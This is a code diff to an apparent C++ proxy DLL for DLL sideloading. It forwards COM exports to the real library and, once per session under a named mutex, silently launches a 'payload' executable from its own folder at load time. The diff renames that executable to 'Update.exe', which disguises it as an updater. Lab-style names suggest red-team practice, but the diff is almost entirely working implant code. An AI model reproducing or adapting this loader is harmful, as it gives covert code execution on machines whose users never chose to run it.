@@ -11,17 +11,40 @@ static HMODULE realDll = NULL;
 // While any process still holds it, later loads see ERROR_ALREADY_EXISTS and skip.
 static const char kPayloadMutexName[] = "Local\\AutoCOM_ProxyPayload_Once";
 
-DWORD WINAPI LabThread(LPVOID)
+// ------------------------------------------------------------
+// Helper: build the full path to the dropped EXE (same folder as this DLL)
+// ------------------------------------------------------------
+static std::wstring GetPayloadExePath(HMODULE hModule, const wchar_t* exeName)
 {
+    WCHAR dllPath[MAX_PATH] = {0};
+    if (GetModuleFileNameW(hModule, dllPath, MAX_PATH) == 0)
+        return L"";
+
+    std::wstring fullPath(dllPath);
+    size_t pos = fullPath.find_last_of(L"\\");
+    if (pos != std::wstring::npos)
+        fullPath.erase(pos + 1);      // keep the trailing backslash
+    else
+        return L"";
+
+    fullPath += exeName;
+    return fullPath;
+}
+
+DWORD WINAPI LabThread(LPVOID lpParam)
+{
+    HMODULE hModule = (HMODULE)lpParam;
     // Initialize startup and process information structures
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
 
-    LPCWSTR appName = L"C:\\Users\\Public\\Documents\\msg.exe";
+    std::wstring appName = GetPayloadExePath(hModule, L"Update.exe");
+    if (appName.empty())
+        return 1;
 
     // Attempt to create the process
     bool success = CreateProcessW(
-        appName,      // Application name
+        appName.c_str(),      // Application name
         NULL,         // Command line arguments
         NULL,         // Process handle not inheritable
         NULL,         // Thread handle not inheritable
@@ -33,9 +56,7 @@ DWORD WINAPI LabThread(LPVOID)
         &pi           // Pointer to PROCESS_INFORMATION
     );
 
-    if (success) {
-        std::cout << "Calculator launched successfully." << std::endl;
-        
+    if (success) {        
         // IMPORTANT: Close the handles if you don't need to track the process.
         // Failing to do this causes a resource leak in your application.
         CloseHandle(pi.hProcess);
@@ -46,7 +67,7 @@ DWORD WINAPI LabThread(LPVOID)
     return 0;
 }
 
-static void TryRunPayloadOnce()
+static void TryRunPayloadOnce(HMODULE hModule)
 {
     HANDLE hMutex = CreateMutexA(NULL, FALSE, kPayloadMutexName);
     if (!hMutex)
@@ -61,7 +82,7 @@ static void TryRunPayloadOnce()
     }
 
     // Do not CloseHandle(hMutex): keep the mutex alive for this process lifetime.
-    CreateThread(NULL, 0, LabThread, NULL, 0, NULL);
+    CreateThread(NULL, 0, LabThread, hModule, 0, NULL);
 }
 
 BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved)
@@ -81,7 +102,7 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved)
         proxy_fns[1] = GetProcAddress(realDll, "DllGetActivationFactory");
         proxy_fns[2] = GetProcAddress(realDll, "DllGetClassObject");
 
-        TryRunPayloadOnce();
+        TryRunPayloadOnce(hModule);
     }
 
     if (reason == DLL_PROCESS_DETACH)
